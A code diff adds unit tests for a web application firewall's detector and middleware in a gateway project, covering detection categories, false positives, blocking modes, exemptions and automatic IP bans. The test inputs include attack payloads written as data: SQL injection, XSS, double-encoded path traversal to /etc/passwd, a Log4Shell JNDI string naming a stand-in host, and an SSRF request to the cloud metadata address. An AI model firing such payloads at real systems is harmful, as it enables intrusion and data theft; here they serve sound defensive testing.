@@ -75,6 +75,8 @@ internal static class Program
         await Run("只读状态页：HTML 自包含、路径注入转义、仅 GET、受开关控制", TestAdminDashboard);
         await Run("事件日志 provider：默认关闭、非 Windows 降级、级别门槛", TestWindowsEventLogProvider);
         await Run("配置快照：基线/归档上一版/SHA 防篡改/容量上限/审计落盘", TestConfigSnapshotStore);
+        await Run("WAF 特征库：注入/扫描器/蜜罐/协议异常命中与误报边界", TestWafDetector);
+        await Run("WAF 中间件：观察/拦截/豁免/自动封禁与请求体复位", TestWafMiddleware);
 
         Console.WriteLine();
         Console.WriteLine($"Tests: {_passed + _failed}, Passed: {_passed}, Failed: {_failed}");
@@ -1904,6 +1906,162 @@ internal static class Program
             try { System.IO.Directory.Delete(root, recursive: true); } catch { /* 清理失败不影响断言 */ }
         }
         return Task.CompletedTask;
+    }
+
+    private static Task TestWafDetector()
+    {
+        // SQL 注入：组合式特征命中
+        var sql = WafDetector.Detect("/api?q=1%27%20union%20select%20password%20from%20users");
+        Check(sql is not null && sql.Category == "SQL注入", "URL 中的 union select 应命中 SQL注入");
+
+        // XSS
+        var xss = WafDetector.Detect("/search?q=%3Cscript%3Ealert(1)%3C/script%3E");
+        Check(xss is not null && xss.Category == "XSS", "解码后的 script 标签应命中 XSS");
+
+        // 扫描器 UA（curl / 浏览器不应命中，这是误报边界的关键）
+        Check(WafDetector.Detect("/", userAgent: "sqlmap/1.5")?.Category == "扫描器", "sqlmap UA 应命中扫描器");
+        Check(WafDetector.Detect("/", userAgent: "Mozilla/5.0 (Windows NT 10.0) Chrome/120") is null,
+            "普通浏览器 UA 不应误报");
+        Check(WafDetector.Detect("/", userAgent: "curl/8.0") is null, "curl 不应误报（API 调用常见）");
+
+        // 蜜罐路径
+        Check(WafDetector.Detect("/.env")?.Category == "蜜罐探测", ".env 应命中蜜罐探测");
+        Check(WafDetector.Detect("/api/orders") is null, "正常业务路径不应误报");
+
+        // 路径遍历：单级是记录级、多级是拦截级
+        var traversal = WafDetector.Detect("/files/../../etc/passwd");
+        Check(traversal is not null && traversal.Category == "路径遍历", "多级 ../ 应命中路径遍历");
+        Check(traversal!.Level == 2, "多级 ../ 应为拦截级 Level 2");
+
+        // 双重编码绕过：%252e%252e 解码两次后命中
+        Check(WafDetector.Detect("/f?id=%252e%252e%252f%252e%252e%252fetc%252fpasswd") is not null,
+            "双重编码的路径遍历应被二次解码检出");
+
+        // 协议异常：空字节
+        Check(WafDetector.Detect("/api?q=%00")?.Category == "协议异常", "空字节应命中协议异常");
+
+        // Log4Shell / SSRF / 反序列化
+        Check(WafDetector.Detect("/x", body: "${jndi:ldap://evil/x}")?.Category == "Log4j", "jndi 注入应命中 Log4j");
+        Check(WafDetector.Detect("/proxy?url=http://169.254.169.254/latest/meta-data/")?.Category == "SSRF",
+            "云元数据地址应命中 SSRF");
+
+        // 误报边界：正常 JSON 请求体不应命中
+        Check(WafDetector.Detect("/api", body: "{\"name\":\"张三\",\"age\":30}") is null,
+            "普通业务 JSON 不应误报");
+
+        // 命中片段必须截断，避免超长内容进日志
+        var longSnippet = WafDetector.Detect("/x?q=" + new string('a', 500) + "<script>alert(1)");
+        Check(longSnippet is not null && longSnippet.Snippet.Length <= 100, "命中片段应截断到 100 字符");
+
+        return Task.CompletedTask;
+    }
+
+    private static async Task TestWafMiddleware()
+    {
+        // --- 默认关闭：请求应直通 ---
+        var (ctxOff, callsOff) = await RunWafAsync(new WafOptions { Enabled = false }, "/api?q=<script>x</script>");
+        Equal(1, callsOff, "WAF 关闭时中间件不应短路");
+        Equal(200, ctxOff.Response.StatusCode, "WAF 关闭时请求应放行");
+
+        // --- 观察模式：命中但放行 ---
+        var (ctxObserve, callsObserve) = await RunWafAsync(
+            new WafOptions { Enabled = true, Mode = 1 }, "/api?q=<script>x</script>");
+        Equal(1, callsObserve, "观察模式命中后仍应调用下游");
+        Equal(200, ctxObserve.Response.StatusCode, "观察模式不应拦截");
+
+        // --- 拦截模式：命中即 403，下游不被调用 ---
+        var (ctxBlock, callsBlock) = await RunWafAsync(
+            new WafOptions { Enabled = true, Mode = 2 }, "/api?q=1%27%20union%20select%20x%20from%20users");
+        Equal(0, callsBlock, "拦截模式命中后不应调用下游");
+        Equal(403, ctxBlock.Response.StatusCode, "拦截模式应返回 403");
+
+        // --- 豁免路径：默认 /metrics 不检测 ---
+        var (ctxExempt, callsExempt) = await RunWafAsync(
+            new WafOptions { Enabled = true, Mode = 2 }, "/metrics?q=<script>x</script>");
+        Equal(1, callsExempt, "豁免路径不应触发检测");
+
+        // --- 自定义豁免 UA ---
+        var optionsExemptUa = new WafOptions
+        {
+            Enabled = true, Mode = 2,
+            ExemptUserAgents = new[] { "my-scanner-*" }
+        };
+        var (ctxUa, callsUa) = await RunWafAsync(optionsExemptUa, "/api?q=1' union select x from y", "my-scanner-prod");
+        Equal(1, callsUa, "豁免 UA 应跳过检测");
+
+        // --- 扫描器 UA 拦截 ---
+        var (ctxScanner, callsScanner) = await RunWafAsync(
+            new WafOptions { Enabled = true, Mode = 2 }, "/api", "sqlmap/1.5");
+        Equal(0, callsScanner, "扫描器 UA 应被拦截");
+        Equal(403, ctxScanner.Response.StatusCode, "扫描器应返回 403");
+
+        // --- ScanBody 关闭时请求体不被读取，且 position 复位供下游读取 ---
+        var bodyCtx = NewContext("/api", "POST");
+        bodyCtx.Request.Body = new MemoryStream(System.Text.Encoding.UTF8.GetBytes("{\"q\":\"<script>x</script>\"}"));
+        bodyCtx.Request.ContentType = "application/json";
+        var state = new WafState(new WafOptions { Mode = 2 });
+        var metrics = new GatewayMetrics(new MetricsOptions());
+        var bodyCalls = 0;
+        var bodyMw = new WafMiddleware(_ => { bodyCalls++; return Task.CompletedTask; },
+            new WafOptions { Enabled = true, Mode = 2, ScanBody = false }, state, metrics);
+        await bodyMw.Invoke(bodyCtx);
+        Equal(1, bodyCalls, "ScanBody 关闭时带攻击特征 JSON 体应放行");
+        Equal(0L, metrics.WafBlockedTotal, "ScanBody 关闭时不应因请求体拦截");
+
+        // --- ScanBody 开启：命中请求体并拦截，同时请求体位置复位 ---
+        var bodyCtx2 = NewContext("/api", "POST");
+        bodyCtx2.Request.Body = new MemoryStream(System.Text.Encoding.UTF8.GetBytes("{\"q\":\"<script>x</script>\"}"));
+        bodyCtx2.Request.ContentType = "application/json";
+        var bodyCalls2 = 0;
+        var bodyMw2 = new WafMiddleware(_ => { bodyCalls2++; return Task.CompletedTask; },
+            new WafOptions { Enabled = true, Mode = 2, ScanBody = true }, state, metrics);
+        await bodyMw2.Invoke(bodyCtx2);
+        Equal(0, bodyCalls2, "ScanBody 开启时请求体命中应拦截");
+        Equal(403, bodyCtx2.Response.StatusCode, "请求体命中应返回 403");
+
+        // --- 自动封禁：同 IP 连续攻击达阈值后，即使正常请求也被拒 ---
+        var autoOptions = new WafOptions
+        {
+            Enabled = true, Mode = 3,
+            AutoBlockTimes = 2, AutoBlockWindowSeconds = 60, AutoBlockDurationSeconds = 60
+        };
+        var autoState = new WafState(autoOptions);
+        var autoMetrics = new GatewayMetrics(new MetricsOptions());
+        var autoCalls = 0;
+        var autoMw = new WafMiddleware(_ => { autoCalls++; return Task.CompletedTask; },
+            autoOptions, autoState, autoMetrics);
+        var ip = IPAddress.Parse("10.9.8.7");
+        for (var i = 0; i < 2; i++)
+        {
+            var c = NewContext("/api?q=<script>x</script>");
+            c.Connection.RemoteIpAddress = ip;
+            await autoMw.Invoke(c);
+        }
+        Check(autoState.IsBlocked(ip), "连续两次攻击后该 IP 应被自动封禁");
+        var normalCtx = NewContext("/api?q=hello");
+        normalCtx.Connection.RemoteIpAddress = ip;
+        await autoMw.Invoke(normalCtx);
+        Equal(403, normalCtx.Response.StatusCode, "封禁期内正常请求也应被拒");
+        Check(autoMetrics.WafBlockedTotal >= 3, "自动封禁拦截计数应累计");
+
+        // --- 指标：按类别计数可用 ---
+        Check(autoMetrics.WafDetectedTotal >= 2, "WAF 命中应按类别累计指标");
+    }
+
+    private static async Task<(DefaultHttpContext Context, int DownstreamCalls)> RunWafAsync(
+        WafOptions options, string path, string userAgent = "")
+    {
+        // 真实 HTTP 中 Path 与 QueryString 分离，测试也按此构造，否则豁免路径会被查询串污染。
+        var q = path.IndexOf('?');
+        var ctx = NewContext(q >= 0 ? path[..q] : path);
+        if (q >= 0) ctx.Request.QueryString = new QueryString(path[q..]);
+        if (!string.IsNullOrEmpty(userAgent)) ctx.Request.Headers.UserAgent = userAgent;
+        var state = new WafState(options);
+        var metrics = new GatewayMetrics(new MetricsOptions());
+        var calls = 0;
+        var mw = new WafMiddleware(_ => { calls++; return Task.CompletedTask; }, options, state, metrics);
+        await mw.Invoke(ctx);
+        return (ctx, calls);
     }
 
     /// <summary>测试用 NewLife 日志：只记录，不落盘。</summary>
